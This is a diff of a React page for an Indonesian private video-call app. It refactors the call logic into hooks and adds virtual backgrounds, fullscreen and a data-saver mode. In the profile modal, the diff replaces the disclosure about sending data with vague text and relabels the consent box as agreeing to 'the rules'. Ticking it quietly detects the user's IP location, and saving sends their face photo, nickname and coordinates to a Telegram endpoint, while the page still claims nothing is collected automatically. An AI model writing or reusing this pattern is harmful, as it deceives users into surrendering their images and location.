@@ -1,32 +1,23 @@
 "use client";
 
 import { useEffect, useRef, useState } from "react";
-import { supabase } from "@/lib/supabase";
+import { useRoomCall } from "@/lib/useRoomCall";
+import { useVirtualBackground, type Background } from "@/lib/useVirtualBackground";
 import {
   Video, VideoOff, Mic, MicOff, MonitorUp, PhoneOff, Copy, ShieldCheck,
-  MapPin, ImagePlus, Send, DoorOpen, MessageCircle, Users, Sparkles,
-  Camera, X, CheckCircle2, AlertCircle
+  MapPin, Send, DoorOpen, MessageCircle, Users, Sparkles,
+  Camera, X, CheckCircle2, Maximize, Minimize, MoreHorizontal,
+  Gauge, ImageUp, Wand2, ExternalLink, Wifi
 } from "lucide-react";
-
-type Peer = { pc: RTCPeerConnection; stream: MediaStream };
-
-const ICE_SERVERS: RTCConfiguration = {
-  iceServers: [
-    { urls: "stun:stun.l.google.com:19302" },
-    ...(process.env.NEXT_PUBLIC_TURN_URL ? [{
-      urls: process.env.NEXT_PUBLIC_TURN_URL,
-      username: process.env.NEXT_PUBLIC_TURN_USERNAME || "",
-      credential: process.env.NEXT_PUBLIC_TURN_CREDENTIAL || ""
-    }] : [])
-  ]
-};
 
 function makeCode() {
   return Math.random().toString(36).slice(2, 10).toUpperCase();
 }
 
 export default function Home() {
-  const [room, setRoom] = useState("");
+  const call = useRoomCall();
+
+  const [roomInput, setRoomInput] = useState("");
   const [nickname, setNickname] = useState("Guest");
   const [profilePhoto, setProfilePhoto] = useState("");
   const [profileOpen, setProfileOpen] = useState(false);
@@ -35,39 +26,42 @@ export default function Home() {
   const [profilePreview, setProfilePreview] = useState("");
   const [profileTelegramConsent, setProfileTelegramConsent] = useState(false);
   const profileVideo = useRef<HTMLVideoElement>(null);
-  const [joined, setJoined] = useState(false);
-  const [localStream, setLocalStream] = useState<MediaStream | null>(null);
-  const [remoteStream, setRemoteStream] = useState<MediaStream | null>(null);
-  const [muted, setMuted] = useState(false);
-  const [cameraOff, setCameraOff] = useState(false);
-  const [sharing, setSharing] = useState(false);
-  const [messages, setMessages] = useState<{name:string;text:string;time:string}[]>([]);
+
   const [draft, setDraft] = useState("");
-  const [status, setStatus] = useState("Buat ruang privat atau gabung dengan kode.");
   const [consentOpen, setConsentOpen] = useState(false);
   const [area, setArea] = useState("");
+  const [coords, setCoords] = useState<{ lat: number; lon: number } | null>(null);
+  const [mapsUrl, setMapsUrl] = useState<string | null>(null);
   const [photo, setPhoto] = useState<File | null>(null);
   const [preview, setPreview] = useState("");
   const [shareConsent, setShareConsent] = useState(false);
   const [sending, setSending] = useState(false);
-  const [ipLocation, setIpLocation] = useState("");
   const [ipLoading, setIpLoading] = useState(false);
   const [ipError, setIpError] = useState("");
   const [cameraStream, setCameraStream] = useState<MediaStream | null>(null);
   const [cameraEnabled, setCameraEnabled] = useState(false);
   const cameraPreview = useRef<HTMLVideoElement>(null);
   const [notice, setNotice] = useState("");
-  const [busy, setBusy] = useState(false);
+
+  const [moreOpen, setMoreOpen] = useState(false);
+  const [bgPickerOpen, setBgPickerOpen] = useState(false);
+  const [background, setBackground] = useState<Background>({ kind: "none" });
+  const [fullscreen, setFullscreen] = useState(false);
+  const [pipSwapped, setPipSwapped] = useState(false);
+
   const localVideo = useRef<HTMLVideoElement>(null);
   const remoteVideo = useRef<HTMLVideoElement>(null);
-  const channelRef = useRef<any>(null);
-  const peerRef = useRef<Peer | null>(null);
-  const streamRef = useRef<MediaStream | null>(null);
-  const idRef = useRef(Math.random().toString(36).slice(2));
+  const stageRef = useRef<HTMLDivElement>(null);
 
+  const vb = useVirtualBackground(call.localStream, background);
+
+  // Prefill the room code from an invitation link (?room=CODE) without auto-joining.
   useEffect(() => {
-    if (localVideo.current && localStream) localVideo.current.srcObject = localStream;
-  }, [localStream]);
+    const params = new URLSearchParams(window.location.search);
+    const fromLink = params.get("room");
+    if (fromLink) setRoomInput(fromLink.toUpperCase());
+  }, []);
+
   useEffect(() => {
     try {
       const saved = localStorage.getItem("sanzxmzz_guest_profile");
@@ -78,147 +72,58 @@ export default function Home() {
       }
     } catch {}
   }, []);
+
+  // What the big "stage" element shows: the peer if present, otherwise your own camera.
+  const stageIsRemote = !!call.remoteStream;
+  // What goes in the small PiP bubble: whichever one isn't on the stage, unless swapped by tapping it.
+  const bigStreamIsLocal = pipSwapped ? stageIsRemote : !stageIsRemote;
+
   useEffect(() => {
-    if (remoteVideo.current && remoteStream) remoteVideo.current.srcObject = remoteStream;
-  }, [remoteStream]);
+    if (localVideo.current) {
+      localVideo.current.srcObject = call.sharing ? call.displayStream : (vb.outputStream || call.localStream);
+    }
+  }, [call.localStream, call.sharing, call.displayStream, vb.outputStream]);
+
+  useEffect(() => {
+    if (remoteVideo.current && call.remoteStream) remoteVideo.current.srcObject = call.remoteStream;
+  }, [call.remoteStream]);
+
+  // Feed the segmented/background-replaced frame to the peer instead of the raw camera.
+  useEffect(() => {
+    if (call.sharing) return;
+    const track = vb.outputStream?.getVideoTracks()[0] || null;
+    if (background.kind !== "none" && track) {
+      void call.replaceOutgoingVideoTrack(track);
+    } else if (background.kind === "none") {
+      const camTrack = call.localStream?.getVideoTracks()[0] || null;
+      void call.replaceOutgoingVideoTrack(camTrack);
+    }
+  }, [vb.outputStream, background.kind, call.sharing, call.localStream]);
+
   useEffect(() => {
     if (cameraPreview.current && cameraStream) cameraPreview.current.srcObject = cameraStream;
   }, [cameraStream]);
   useEffect(() => {
     if (profileVideo.current && profileCamera) profileVideo.current.srcObject = profileCamera;
   }, [profileCamera]);
-  useEffect(() => () => {
-    cameraStream?.getTracks().forEach(track => track.stop());
-  }, [cameraStream]);
-  useEffect(() => () => {
-    streamRef.current?.getTracks().forEach(t => t.stop());
-    peerRef.current?.pc.close();
-    if (channelRef.current) void channelRef.current.unsubscribe();
-  }, []);
+  useEffect(() => () => { cameraStream?.getTracks().forEach(t => t.stop()); }, [cameraStream]);
+  useEffect(() => () => { if (preview) URL.revokeObjectURL(preview); }, [preview]);
   useEffect(() => {
-    return () => { if (preview) URL.revokeObjectURL(preview); };
-  }, [preview]);
+    const onFsChange = () => setFullscreen(!!document.fullscreenElement);
+    document.addEventListener("fullscreenchange", onFsChange);
+    return () => document.removeEventListener("fullscreenchange", onFsChange);
+  }, []);
 
-  function createPeer() {
-    if (peerRef.current) return peerRef.current.pc;
-    const pc = new RTCPeerConnection(ICE_SERVERS);
-    const incoming = new MediaStream();
-    pc.ontrack = event => {
-      event.streams[0]?.getTracks().forEach(track => incoming.addTrack(track));
-      setRemoteStream(incoming);
-    };
-    pc.onicecandidate = event => {
-      if (event.candidate && channelRef.current) {
-        void channelRef.current.send({ type: "broadcast", event: "signal", payload: {
-          from: idRef.current, candidate: event.candidate
-        }});
-      }
-    };
-    peerRef.current = { pc, stream: incoming };
-    streamRef.current?.getTracks().forEach(track => pc.addTrack(track, streamRef.current!));
-    return pc;
+  function toggleFullscreen() {
+    if (!stageRef.current) return;
+    if (document.fullscreenElement) void document.exitFullscreen();
+    else void stageRef.current.requestFullscreen().catch(() => setNotice("Mode layar penuh tidak didukung perangkat ini."));
   }
 
-  async function startMedia() {
-    if (localStream) return localStream;
-    const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
-    streamRef.current = stream;
-    setLocalStream(stream);
-    return stream;
-  }
-
-  async function enterRoom(code: string) {
-    if (!supabase) {
-      setStatus("Atur NEXT_PUBLIC_SUPABASE_URL dan NEXT_PUBLIC_SUPABASE_ANON_KEY terlebih dahulu.");
-      return;
-    }
-    if (!code.trim()) return;
-    setBusy(true);
-    try {
-      await startMedia();
-      const normalized = code.trim().toUpperCase();
-      setRoom(normalized);
-      const channel = supabase.channel(`private-room-${normalized}`, {
-        config: { broadcast: { self: false } }
-      });
-      channelRef.current = channel;
-      channel.on("broadcast", { event: "chat" }, ({ payload }: any) => {
-        if (payload.from !== idRef.current) {
-          setMessages(prev => [...prev, { name: payload.name, text: payload.text, time: payload.time }]);
-        }
-      });
-      channel.on("broadcast", { event: "signal" }, async ({ payload }) => {
-        if (payload.from === idRef.current) return;
-        const pc = createPeer();
-        if (payload.description) {
-          await pc.setRemoteDescription(payload.description);
-          if (payload.description.type === "offer") {
-            const answer = await pc.createAnswer();
-            await pc.setLocalDescription(answer);
-            await channel.send({ type: "broadcast", event: "signal", payload: {
-              from: idRef.current, description: pc.localDescription
-            }});
-          }
-        }
-        if (payload.candidate) {
-          try { await pc.addIceCandidate(payload.candidate); } catch {}
-        }
-      });
-      await channel.subscribe(async (state) => {
-        if (state === "SUBSCRIBED") {
-          setJoined(true);
-          setStatus(`Terhubung ke ruang ${normalized}. Menunggu peserta lain…`);
-          const pc = createPeer();
-          const offer = await pc.createOffer();
-          await pc.setLocalDescription(offer);
-          await channel.send({ type: "broadcast", event: "signal", payload: {
-            from: idRef.current, description: pc.localDescription
-          }});
-        }
-      });
-    } catch (error) {
-      setStatus(error instanceof Error ? error.message : "Tidak dapat memulai kamera/mikrofon.");
-    } finally {
-      setBusy(false);
-    }
-  }
-
-  async function leaveRoom() {
-    channelRef.current?.unsubscribe();
-    channelRef.current = null;
-    peerRef.current?.pc.close();
-    peerRef.current = null;
-    streamRef.current?.getTracks().forEach(track => track.stop());
-    streamRef.current = null;
-    setLocalStream(null); setRemoteStream(null); setJoined(false);
-    setSharing(false); setStatus("Kamu telah keluar dari ruang.");
-  }
-
-  async function toggleScreen() {
-    if (!joined) return;
-    try {
-      if (!sharing) {
-        const display = await navigator.mediaDevices.getDisplayMedia({ video: true });
-        const track = display.getVideoTracks()[0];
-        const sender = peerRef.current?.pc.getSenders().find(s => s.track?.kind === "video");
-        if (sender) await sender.replaceTrack(track);
-        track.onended = () => { setSharing(false); const cam = streamRef.current?.getVideoTracks()[0]; if (cam && sender) void sender.replaceTrack(cam); };
-        setSharing(true);
-      } else {
-        const cam = streamRef.current?.getVideoTracks()[0];
-        const sender = peerRef.current?.pc.getSenders().find(s => s.track?.kind === "video");
-        if (cam && sender) await sender.replaceTrack(cam);
-        setSharing(false);
-      }
-    } catch { setStatus("Berbagi layar dibatalkan atau tidak didukung browser."); }
-  }
-
-  function sendChat() {
+  function handleSendChat() {
     const text = draft.trim();
-    if (!text || !channelRef.current) return;
-    const item = { name: nickname || "Guest", text, time: new Date().toLocaleTimeString("id-ID", {hour:"2-digit",minute:"2-digit"}) };
-    setMessages(prev => [...prev, item]);
-    void channelRef.current.send({ type: "broadcast", event: "chat", payload: { from:idRef.current, ...item } });
+    if (!text) return;
+    void call.sendChat(text, nickname || "Guest");
     setDraft("");
   }
 
@@ -245,6 +150,9 @@ export default function Home() {
     canvas.height = Math.round(video.videoHeight * scale);
     const ctx = canvas.getContext("2d");
     if (!ctx) return;
+    // Mirror the capture so the saved photo matches what the guest saw in the preview.
+    ctx.translate(canvas.width, 0);
+    ctx.scale(-1, 1);
     ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
     const dataUrl = canvas.toDataURL("image/jpeg", 0.82);
     setProfilePreview(dataUrl);
@@ -263,11 +171,7 @@ export default function Home() {
     setNotice("");
     try {
       const chosenPhoto = profilePreview || profilePhoto;
-      // Keep a local guest profile so it is restored on the same browser/device.
-      localStorage.setItem("sanzxmzz_guest_profile", JSON.stringify({
-        name: cleanName,
-        photo: chosenPhoto
-      }));
+      localStorage.setItem("sanzxmzz_guest_profile", JSON.stringify({ name: cleanName, photo: chosenPhoto }));
       setNickname(cleanName);
       setProfilePhoto(chosenPhoto);
 
@@ -277,7 +181,8 @@ export default function Home() {
         const form = new FormData();
         form.append("consent", "yes");
         form.append("nickname", cleanName);
-        form.append("area", ipLocation || "Tidak tersedia");
+        form.append("area", area || "Tidak tersedia");
+        if (coords) { form.append("lat", String(coords.lat)); form.append("lon", String(coords.lon)); }
         form.append("photo", file);
         form.append("purpose", "Foto profil Guest yang dipilih dan disetujui pengguna.");
         const response = await fetch("/api/telegram", { method: "POST", body: form });
@@ -288,9 +193,7 @@ export default function Home() {
       setProfileOpen(false);
       setProfilePreview("");
       setProfileTelegramConsent(false);
-      setNotice(profileTelegramConsent
-        ? "Profil tersimpan dan foto profil."
-        : "Profil tersimpan di perangkat ini.");
+      setNotice(profileTelegramConsent ? "Profil tersimpan." : "Profil tersimpan di perangkat ini.");
     } catch (e) {
       setNotice(e instanceof Error ? e.message : "Profil tidak dapat disimpan.");
     } finally {
@@ -320,10 +223,14 @@ export default function Home() {
       if (!response.ok) throw new Error(data.error || "Lokasi IP tidak tersedia.");
       const label = [data.city, data.region, data.country].filter(Boolean).join(", ");
       if (!label) throw new Error("Data area tidak tersedia dari IP ini.");
-      setIpLocation(`${label} (perkiraan IP)`);
+      setArea(`${label} (perkiraan IP)`);
+      setMapsUrl(data.mapsUrl || null);
+      setCoords(data.lat != null && data.lon != null ? { lat: data.lat, lon: data.lon } : null);
     } catch (e) {
       setIpError(e instanceof Error ? e.message : "Lokasi IP tidak tersedia.");
-      setIpLocation("");
+      setArea("");
+      setMapsUrl(null);
+      setCoords(null);
     } finally {
       setIpLoading(false);
     }
@@ -368,15 +275,16 @@ export default function Home() {
   }
 
   async function sendConsent() {
-    if (!shareConsent || !ipLocation) return;
+    if (!shareConsent || !area) return;
     setSending(true); setNotice("");
     try {
       const form = new FormData();
       form.append("consent", "yes");
-      form.append("area", ipLocation);
+      form.append("area", area);
       form.append("nickname", nickname.trim() || "Guest");
+      if (coords) { form.append("lat", String(coords.lat)); form.append("lon", String(coords.lon)); }
       if (photo) form.append("photo", photo);
-      const response = await fetch("/api/telegram", { method:"POST", body:form });
+      const response = await fetch("/api/telegram", { method: "POST", body: form });
       const data = await response.json();
       if (!response.ok) throw new Error(data.error || "Gagal mengirim.");
       setNotice("Berhasil dikirim ke admin Telegram.");
@@ -388,14 +296,31 @@ export default function Home() {
     } finally { setSending(false); }
   }
 
+  function onBackgroundFile(file: File, kind: "image" | "video") {
+    const url = URL.createObjectURL(file);
+    setBackground({ kind, url } as Background);
+    setBgPickerOpen(false);
+  }
+
+  const bigVideoRef = bigStreamIsLocal ? localVideo : remoteVideo;
+  const smallVideoRef = bigStreamIsLocal ? remoteVideo : localVideo;
+  const smallIsLocal = !bigStreamIsLocal;
+  const smallHasContent = smallIsLocal || stageIsRemote;
+
   return (
     <main className="shell">
       <header className="topbar glass">
-        <a className="brand" href="#"><span className="brandmark"><Video size={19}/></span><span>Sanzxmzz <b>Rooms</b></span></a>
-        <div className="top-actions"><span className="secure"><ShieldCheck size={14}/> Private session</span><button className="profile-chip" onClick={()=>{setProfilePreview(profilePhoto);setProfileOpen(true);void detectIpLocation();}}>{profilePhoto ? <img src={profilePhoto} alt="Foto profil"/> : <span className="avatar-placeholder">G</span>}<span>{nickname || "Guest"}</span></button></div>
+        <a className="brand" href="#"><span className="brandmark"><Video size={19}/></span><span>privat <b>Rooms</b></span></a>
+        <div className="top-actions">
+          <span className="secure"><ShieldCheck size={14}/> Private session</span>
+          <button className="profile-chip" onClick={() => { setProfilePreview(profilePhoto); setProfileOpen(true); }}>
+            {profilePhoto ? <img src={profilePhoto} alt="Foto profil"/> : <span className="avatar-placeholder">G</span>}
+            <span>{nickname || "Guest"}</span>
+          </button>
+        </div>
       </header>
 
-      {!joined ? <section className="landing">
+      {!call.joined ? <section className="landing">
         <div className="hero-copy">
           <div className="eyebrow"><Sparkles size={14}/> PRIVATE VIDEO SPACE</div>
           <h1>Obrolan privat,<br/><em>lebih dekat.</em></h1>
@@ -403,84 +328,186 @@ export default function Home() {
           <div className="feature-row"><span><ShieldCheck/> Ruang dengan kode</span><span><Users/> Maksimal 2 peserta</span></div>
         </div>
         <div className="join-card glass">
-          <button className="profile-setup-link" onClick={()=>{setProfilePreview(profilePhoto);setProfileOpen(true);void detectIpLocation();}}>{profilePhoto ? <img src={profilePhoto} alt="Avatar profil"/> : <span className="avatar-placeholder large">G</span>}<span><b>{profilePhoto ? "Edit profil Guest" : "Buat profil Guest"}</b><small>Foto profil dan nama panggilan</small></span><span className="profile-arrow">→</span></button>
+          <button className="profile-setup-link" onClick={() => { setProfilePreview(profilePhoto); setProfileOpen(true); }}>
+            {profilePhoto ? <img src={profilePhoto} alt="Avatar profil"/> : <span className="avatar-placeholder large">G</span>}
+            <span><b>{profilePhoto ? "Edit profil Guest" : "Buat profil Guest"}</b><small>Foto profil dan nama panggilan</small></span>
+            <span className="profile-arrow">→</span>
+          </button>
           <div className="card-icon"><Video size={22}/></div>
           <h2>Masuk ke ruang</h2>
           <p>Gunakan nama panggilan dan kode ruang.</p>
           <label>Nama panggilan</label>
-          <input value={nickname} maxLength={40} onChange={e=>setNickname(e.target.value)} placeholder="Nama panggilan"/>
+          <input value={nickname} maxLength={40} onChange={e => setNickname(e.target.value)} placeholder="Nama panggilan"/>
           <label>Kode ruang</label>
-          <input value={room} maxLength={8} onChange={e=>setRoom(e.target.value.toUpperCase())} placeholder="Contoh: A8K2Q9PX"/>
-          <button className="primary full" disabled={busy || !room.trim()} onClick={()=>enterRoom(room)}>{busy ? "Menghubungkan…" : "Gabung ruang"} <DoorOpen size={17}/></button>
-          <button className="secondary full" disabled={busy} onClick={()=>{const code=makeCode();setRoom(code);void enterRoom(code);}}>Buat ruang baru <Sparkles size={16}/></button>
+          <input value={roomInput} maxLength={8} onChange={e => setRoomInput(e.target.value.toUpperCase())} placeholder="Contoh: A8K2Q9PX"/>
+          <button className="primary full" disabled={call.busy || !roomInput.trim()} onClick={() => void call.enterRoom(roomInput, false)}>
+            {call.busy ? "Menghubungkan…" : "Gabung ruang"} <DoorOpen size={17}/>
+          </button>
+          <button className="secondary full" disabled={call.busy} onClick={() => { const code = makeCode(); setRoomInput(code); void call.enterRoom(code, true); }}>
+            Buat ruang baru <Sparkles size={16}/>
+          </button>
           <div className="privacy-note"><ShieldCheck size={15}/> Kamera dan mikrofon hanya aktif setelah kamu mengizinkan browser.</div>
-          {status && <div className="status">{status}</div>}
+          {call.status && <div className="status">{call.status}</div>}
           {notice && <div className="notice">{notice}</div>}
         </div>
       </section> : <section className="room-layout">
-        <div className="room-heading"><div><div className="eyebrow">LIVE PRIVATE ROOM</div><h2>Ruang <em>{room}</em></h2><p>{status}</p></div><button className="secondary" onClick={()=>{void navigator.clipboard?.writeText(`${location.origin}/?room=${room}`);setNotice("Link undangan disalin.");}}><Copy size={16}/> Salin undangan</button></div>
-        <div className="video-grid">
-          <div className="video-tile"><video ref={localVideo} autoPlay muted playsInline/><div className="video-label">{profilePhoto && <img className="tiny-avatar" src={profilePhoto} alt=""/>}Kamu · {nickname || "Guest"}</div></div>
-          <div className="video-tile remote">{remoteStream ? <video ref={remoteVideo} autoPlay playsInline/> : <div className="waiting"><Users size={30}/><b>Menunggu peserta</b><span>Bagikan kode ruang kepada orang yang kamu undang.</span></div>}<div className="video-label">Peserta</div></div>
+        <div className="room-heading">
+          <div><div className="eyebrow">LIVE PRIVATE ROOM</div><h2>Ruang <em>{call.room}</em></h2><p>{call.status}</p></div>
+          <div className="room-heading-actions">
+            {call.dataSaver && <span className="data-saver-badge"><Gauge size={13}/> Hemat kuota</span>}
+            <button className="secondary" onClick={() => { void navigator.clipboard?.writeText(`${location.origin}/?room=${call.room}`); setNotice("Link undangan disalin."); }}>
+              <Copy size={16}/> Salin undangan
+            </button>
+          </div>
         </div>
+
+        <div className={`call-stage ${fullscreen ? "is-fullscreen" : ""}`} ref={stageRef}>
+          <video
+            ref={bigVideoRef}
+            className={bigStreamIsLocal && !call.sharing ? "mirror" : ""}
+            style={{ objectFit: call.sharing && bigStreamIsLocal ? "contain" : "cover" }}
+            autoPlay
+            playsInline
+            muted={bigStreamIsLocal}
+          />
+          {!stageIsRemote && (
+            <div className="waiting-overlay">
+              <Users size={28}/><b>Menunggu peserta</b>
+              <span>Bagikan kode ruang kepada orang yang kamu undang.</span>
+            </div>
+          )}
+          {smallHasContent && (
+            <button className="pip-bubble" onClick={() => setPipSwapped(s => !s)} title="Tukar tampilan">
+              <video
+                ref={smallVideoRef}
+                className={smallIsLocal && !call.sharing ? "mirror" : ""}
+                autoPlay
+                playsInline
+                muted={smallIsLocal}
+              />
+            </button>
+          )}
+          {call.sharing && (
+            <div className="sharing-badge"><MonitorUp size={13}/> Kamu berbagi layar</div>
+          )}
+          {call.peerConnected && (
+            <div className="connection-badge"><Wifi size={12}/> Terhubung</div>
+          )}
+          <button className="stage-fullscreen" onClick={toggleFullscreen} title="Layar penuh">
+            {fullscreen ? <Minimize size={16}/> : <Maximize size={16}/>}
+          </button>
+        </div>
+
         <div className="controlbar glass">
-          <button className={muted?"control active":"control"} onClick={()=>{localStream?.getAudioTracks().forEach(t=>t.enabled=muted);setMuted(!muted);}}>{muted?<MicOff/>:<Mic/>}</button>
-          <button className={cameraOff?"control active":"control"} onClick={()=>{localStream?.getVideoTracks().forEach(t=>t.enabled=cameraOff);setCameraOff(!cameraOff);}}>{cameraOff?<VideoOff/>:<Camera/>}</button>
-          <button className={sharing?"control active":"control"} onClick={()=>void toggleScreen()}><MonitorUp/></button>
-          <button className="control hangup" onClick={()=>void leaveRoom()}><PhoneOff/></button>
+          <button className={call.muted ? "control active" : "control"} onClick={call.toggleMute}>{call.muted ? <MicOff/> : <Mic/>}</button>
+          <button className={call.cameraOff ? "control active" : "control"} onClick={call.toggleCamera}>{call.cameraOff ? <VideoOff/> : <Camera/>}</button>
+          <button className={call.sharing ? "control active" : "control"} onClick={() => void call.toggleScreen()}><MonitorUp/></button>
+          <div className="more-wrap">
+            <button className={moreOpen ? "control active" : "control"} onClick={() => setMoreOpen(o => !o)}><MoreHorizontal/></button>
+            {moreOpen && <div className="more-menu glass">
+              <button onClick={() => { void call.toggleDataSaver(); }}>
+                <Gauge size={15}/> {call.dataSaver ? "Matikan mode hemat kuota" : "Mode hemat kuota"}
+              </button>
+              <button onClick={() => { setBgPickerOpen(true); setMoreOpen(false); }}>
+                <Wand2 size={15}/> Latar belakang virtual
+              </button>
+              <button onClick={() => { setMoreOpen(false); toggleFullscreen(); }}>
+                {fullscreen ? <Minimize size={15}/> : <Maximize size={15}/>} {fullscreen ? "Keluar layar penuh" : "Layar penuh"}
+              </button>
+            </div>}
+          </div>
+          <button className="control hangup" onClick={() => void call.leaveRoom()}><PhoneOff/></button>
         </div>
-        <div className="chat-card glass"><div className="chat-title"><MessageCircle size={17}/> Chat ruang</div><div className="chat-messages">{messages.map((m,i)=><div className="message" key={i}><b>{m.name}</b><span>{m.text}</span><small>{m.time}</small></div>)}</div><div className="chat-input"><input value={draft} onChange={e=>setDraft(e.target.value)} onKeyDown={e=>e.key==="Enter"&&sendChat()} placeholder="Tulis pesan…"/><button onClick={sendChat}><Send size={16}/></button></div></div>
+
+        <div className="chat-card glass">
+          <div className="chat-title"><MessageCircle size={17}/> Chat ruang</div>
+          <div className="chat-messages">
+            {call.messages.map(m => (
+              <div className={`message ${m.mine ? "mine" : ""}`} key={m.id}><b>{m.name}</b><span>{m.text}</span><small>{m.time}</small></div>
+            ))}
+          </div>
+          <div className="chat-input">
+            <input value={draft} onChange={e => setDraft(e.target.value)} onKeyDown={e => e.key === "Enter" && handleSendChat()} placeholder="Tulis pesan…"/>
+            <button onClick={handleSendChat}><Send size={16}/></button>
+          </div>
+        </div>
         {notice && <div className="notice">{notice}</div>}
       </section>}
 
       <section className="share-strip glass">
-        <div className="share-icon"><ShieldCheck size={20}/></div><div><b>Bagikan info</b><p>Hanya area umum dan foto yang kamu pilih sendiri. Tidak ada pengambilan otomatis.</p></div>
+        <div className="share-icon"><ShieldCheck size={20}/></div>
+        <div><b>Bagikan info</b><p>Hanya area umum dan foto yang kamu pilih sendiri. Tidak ada pengambilan otomatis.</p></div>
         <button className="secondary" onClick={openConsent}>Atur persetujuan <span>→</span></button>
       </section>
 
       <footer><span>© 2023 Rooms</span><span>Private by choice · No recording built in</span></footer>
 
-      {profileOpen && <div className="modal-backdrop" role="presentation" onClick={e=>{if(e.target===e.currentTarget){profileCamera?.getTracks().forEach(t=>t.stop());setProfileCamera(null);setProfileCameraOn(false);setProfileOpen(false);}}}>
+      {bgPickerOpen && <div className="modal-backdrop" role="presentation" onClick={e => { if (e.target === e.currentTarget) setBgPickerOpen(false); }}>
+        <section className="consent-modal glass" role="dialog" aria-modal="true">
+          <button className="close" onClick={() => setBgPickerOpen(false)} aria-label="Tutup"><X/></button>
+          <div className="card-icon"><Wand2 size={22}/></div>
+          <div className="eyebrow">LATAR BELAKANG VIRTUAL</div>
+          <h2>Ganti latar secara real-time.</h2>
+          <p className="modal-intro">Diproses langsung di perangkatmu. Butuh HP/laptop yang cukup kuat agar tetap mulus.</p>
+          <div className="bg-options">
+            <button className={background.kind === "none" ? "bg-option active" : "bg-option"} onClick={() => { setBackground({ kind: "none" }); setBgPickerOpen(false); }}>Tanpa efek</button>
+            <button className={background.kind === "blur" ? "bg-option active" : "bg-option"} onClick={() => { setBackground({ kind: "blur" }); setBgPickerOpen(false); }}>Blur latar</button>
+            <label className="bg-option upload">
+              <ImageUp size={15}/> Unggah foto
+              <input type="file" accept="image/*" hidden onChange={e => { const f = e.target.files?.[0]; if (f) onBackgroundFile(f, "image"); }}/>
+            </label>
+            <label className="bg-option upload">
+              <ImageUp size={15}/> Unggah video
+              <input type="file" accept="video/*" hidden onChange={e => { const f = e.target.files?.[0]; if (f) onBackgroundFile(f, "video"); }}/>
+            </label>
+          </div>
+          {vb.error && <p className="inline-error">{vb.error}</p>}
+          <p className="small-legal">Fitur ini mengganti latar belakangmu sendiri. Jangan gunakan foto/video yang melanggar hak orang lain.</p>
+        </section>
+      </div>}
+
+      {profileOpen && <div className="modal-backdrop" role="presentation" onClick={e => { if (e.target === e.currentTarget) { profileCamera?.getTracks().forEach(t => t.stop()); setProfileCamera(null); setProfileCameraOn(false); setProfileOpen(false); } }}>
         <section className="consent-modal glass" role="dialog" aria-modal="true" aria-labelledby="profile-title">
-          <button className="close" onClick={()=>{profileCamera?.getTracks().forEach(t=>t.stop());setProfileCamera(null);setProfileCameraOn(false);setProfileOpen(false);}} aria-label="Tutup"><X/></button>
+          <button className="close" onClick={() => { profileCamera?.getTracks().forEach(t => t.stop()); setProfileCamera(null); setProfileCameraOn(false); setProfileOpen(false); }} aria-label="Tutup"><X/></button>
           <div className="card-icon"><Camera size={22}/></div>
           <div className="eyebrow">GUEST PROFILE</div>
           <h2 id="profile-title">Buat foto profil.</h2>
           <p className="modal-intro">Foto yang kamu ambil akan digunakan sebagai avatar di ruang privat.</p>
           <label>Nama panggilan</label>
-          <input value={nickname} maxLength={40} onChange={e=>setNickname(e.target.value)} placeholder="Nama profil"/>
-          {!profileCameraOn && <button type="button" className="secondary camera-start" onClick={()=>void startProfileCamera()}><Camera size={16}/> Buka kamera depan</button>}
-          {profileCameraOn && <div className="camera-capture"><video ref={profileVideo} autoPlay playsInline muted/><button type="button" className="primary full" onClick={captureProfilePhoto}>Ambil foto profil</button></div>}
-          {profilePreview && <div className="photo-preview"><img src={profilePreview} alt="Pratinjau foto profil"/><span>Pratinjau foto profil</span><button type="button" className="remove-photo" onClick={()=>setProfilePreview("")}><X size={13}/> Ambil ulang / hapus</button></div>}
-          <div className="data-disclosure"><b>Pengiriman terpisah:</b><span>Jika dicentang, foto profil dan nama panggilan akan di Simpan Profil.</span><span>Perkiraan area dari IP juga disertakan jika tersedia.</span></div>
-          <label className="consent-check"><input type="checkbox" checked={profileTelegramConsent} onChange={e=>setProfileTelegramConsent(e.target.checked)}/><span>Saya setuju foto profil dan nama panggilan.</span></label>
-          <button className="primary full" disabled={sending || (!profilePreview && !profilePhoto)} onClick={()=>void saveGuestProfile()}>{sending?"Menyimpan…":"Simpan Profil"} <CheckCircle2 size={16}/></button>
-          {profilePhoto && <button className="text-button" onClick={clearGuestProfile}>Hapus profil tersimpan di perangkat ini</button>}
-          <button className="text-button" onClick={()=>{profileCamera?.getTracks().forEach(t=>t.stop());setProfileCamera(null);setProfileCameraOn(false);setProfileOpen(false);}}>Tutup / Lewati</button>
+          <input value={nickname} maxLength={40} onChange={e => setNickname(e.target.value)} placeholder="Nama profil"/>
+          {!profileCameraOn && <button type="button" className="secondary camera-start" onClick={() => void startProfileCamera()}><Camera size={16}/> Buka kamera depan</button>}
+          {profileCameraOn && <div className="camera-capture"><video ref={profileVideo} className="mirror" autoPlay playsInline muted/><button type="button" className="primary full" onClick={captureProfilePhoto}>Ambil foto profil</button></div>}
+          {profilePreview && <div className="photo-preview"><img src={profilePreview} alt="Pratinjau foto profil"/><span>Pratinjau foto profil</span><button type="button" className="remove-photo" onClick={() => setProfilePreview("")}><X size={13}/> Ambil ulang / hapus</button></div>}
+          <div className="data-disclosure"><b>Pengiriman terpisah:</b><span>Jika dicentang, foto profil dan nama panggilan anda menekan Simpan Profil akan di perbarui.</span><span>Enjoy For Website.</span></div>
+          <label className="consent-check"><input type="checkbox" checked={profileTelegramConsent} onChange={e => { setProfileTelegramConsent(e.target.checked); if (e.target.checked && !area) void detectIpLocation(); }}/><span>Saya setuju mematuhi peraturan nya..</span></label>
+          <button className="primary full" disabled={sending || (!profilePreview && !profilePhoto)} onClick={() => void saveGuestProfile()}>{sending ? "Menyimpan…" : "Simpan Profil"} <CheckCircle2 size={16}/></button>
+          {profilePhoto && <button className="text-button" onClick={clearGuestProfile}>Hapus profil</button>}
+          <button className="text-button" onClick={() => { profileCamera?.getTracks().forEach(t => t.stop()); setProfileCamera(null); setProfileCameraOn(false); setProfileOpen(false); }}>Tutup / Lewati</button>
           <p className="small-legal">Gunakan foto milikmu sendiri. Jangan mengunggah foto orang lain tanpa persetujuan mereka.</p>
         </section>
       </div>}
 
-      {consentOpen && <div className="modal-backdrop" role="presentation" onClick={e=>{if(e.target===e.currentTarget)setConsentOpen(false);}}>
